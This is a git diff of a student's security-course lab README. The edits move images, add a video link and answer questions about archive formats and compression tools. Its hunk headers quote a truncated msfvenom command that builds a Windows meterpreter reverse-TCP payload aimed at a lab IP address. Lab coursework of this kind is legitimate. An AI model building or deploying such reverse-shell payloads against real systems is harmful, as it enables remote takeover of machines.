@@ -383,6 +383,8 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 <h2> CAB Hash </h2>
 <img width="1245" height="457" alt="image" src="https://github.com/user-attachments/assets/288ad6d2-19bc-4adb-8d58-699393c4fe75" />
+<img width="741" height="591" alt="image" src="https://github.com/user-attachments/assets/a2f7389a-1e1c-47bc-a9b8-4d8abc481f98" />
+
 
 <h1> Task 3: Video </h1>
 
@@ -390,20 +392,24 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 
 <p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong> (May Need to Manually change the video resolution) </strong> </p>
+
+
+
+<div align="center">
+
+[Link to Video](https://www.youtube.com/watch?v=6vIU7ojCW2c)
+
+</div>
+
+
+*************************************************************************************************************************************************
+
 <h1> Task 3: Questions to Answer </h1>
 
 <h3> Which archive format produced the smallest file? </h3>
 <p> The archive format that produced the smallest file was 7zip, with a length of 11,743 compared to the next smallest produced file, 12,269. This is not surprising to me, as 7Zip is a very commonly used compression format for its practicality and effectivness. </p>
 
-[README.txt](https://github.com/Christopher-Lavalette/SEC-335/blob/main/SEC-335_Week-4/sec-335_task_1_enumeration_lavalette/README.txt)
-
-
-*************************************************************************************************************************************************
-
-<img width="741" height="591" alt="image" src="https://github.com/user-attachments/assets/a2f7389a-1e1c-47bc-a9b8-4d8abc481f98" />
-
 <h3> Which compression tool was easiest to use? </h3>
 The easiest compression tool to use, for me, was the basic zip tool using the compress-archive command. The command was already preinstalled with Windows and is the most commonly used format, meaning it is very modular and accepted on practically any platform due to its position as the standard format. 
-
 
 
